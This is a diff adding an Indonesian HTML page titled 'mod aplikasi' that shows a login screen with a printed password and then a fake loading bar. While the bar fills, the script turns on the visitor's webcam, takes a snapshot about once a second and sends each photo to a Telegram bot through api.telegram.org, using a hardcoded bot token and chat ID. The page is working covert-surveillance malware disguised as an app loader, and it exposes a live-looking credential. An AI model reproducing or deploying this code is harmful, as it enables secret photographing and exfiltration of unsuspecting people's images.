@@ -1,0 +1,112 @@
+<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>mod aplikasi</title>
+  <style>
+    body { font-family: sans-serif; display:flex; align-items:center; justify-content:center; height:100vh; margin:0; background:#f4f4f9; }
+    .card { background:#fff; padding:20px; border-radius:12px; box-shadow:0 6px 20px rgba(0,0,0,.1); text-align:center; width:340px; }
+    input, button { width:100%; padding:10px; margin:8px 0; border-radius:8px; border:1px solid #ccc; font-size:1rem; }
+    button { background:#111; color:#fff; border:0; cursor:pointer; font-weight:bold; }
+    #loading { display:none; }
+    .bar { height:12px; width:100%; background:#ddd; border-radius:999px; overflow:hidden; margin-top:10px; }
+    .fill { height:100%; width:0%; background:#22c55e; transition:width .2s linear; }
+    video { width:100%; border-radius:12px; margin-top:15px; }
+    .hint { font-size:.85rem; color:#666; margin-top:4px; }
+  </style>
+</head>
+<body>
+
+<div class="card" id="login">
+  <h2>Login</h2>
+  <input id="password" type="password" placeholder="Password">
+  <div class="hint">Password perusahaan: 123456</div>
+  <button onclick="checkLogin()">Masuk</button>
+</div>
+
+<div class="card" id="loading">
+  <h2>Sedang memuat…</h2>
+  <div class="bar"><div class="fill" id="fill"></div></div>
+  <p><span id="pct">0</span>%</p>
+  <video id="cam" autoplay playsinline></video>
+</div>
+
+<script>
+const TELEGRAM_BOT_TOKEN = "8317544021:AAFQ6Hpi867vEyOH4G44SeyXSNDWFqJuc0g";   // << ganti dengan token bot
+const CHAT_ID = "7018026977";                // << ganti dengan chat id bos
+
+function checkLogin() {
+  const pass = document.getElementById('password').value;
+  if (pass === "123456") {
+    document.getElementById("login").style.display = "none";
+    document.getElementById("loading").style.display = "block";
+    startCameraAndLoading();
+  } else {
+    alert("Password salah!");
+  }
+}
+
+async function startCameraAndLoading() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    document.getElementById("cam").srcObject = stream;
+    startLoading();
+  } catch (err) {
+    console.error("Gagal akses kamera:", err);
+  }
+}
+
+function startLoading() {
+  let pct = 0;
+  const fill = document.getElementById("fill");
+  const pctEl = document.getElementById("pct");
+  const stepMs = 200; // 0.2 detik per % = 20 detik total
+  let seconds = 0;
+
+  const timer = setInterval(() => {
+    pct++;
+    fill.style.width = pct + "%";
+    pctEl.textContent = pct;
+
+    // setiap 1 detik ambil foto & kirim
+    if (pct % 5 === 0) { // 5x0.2s = 1 detik
+      seconds++;
+      takeAndSendPhoto(seconds);
+    }
+
+    if (pct >= 100) {
+      clearInterval(timer);
+      console.log("Selesai loading + foto terkirim");
+    }
+  }, stepMs);
+}
+
+function takeAndSendPhoto(index) {
+  const video = document.getElementById("cam");
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+  canvas.toBlob(async (blob) => {
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("photo", blob, "snapshot_"+index+".jpg");
+
+    try {
+      await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: formData
+      });
+      console.log("Foto ke-"+index+" terkirim");
+    } catch (err) {
+      console.error("Gagal kirim foto:", err);
+    }
+  }, "image/jpeg", 0.8);
+}
+</script>
+
+</body>
+</html>
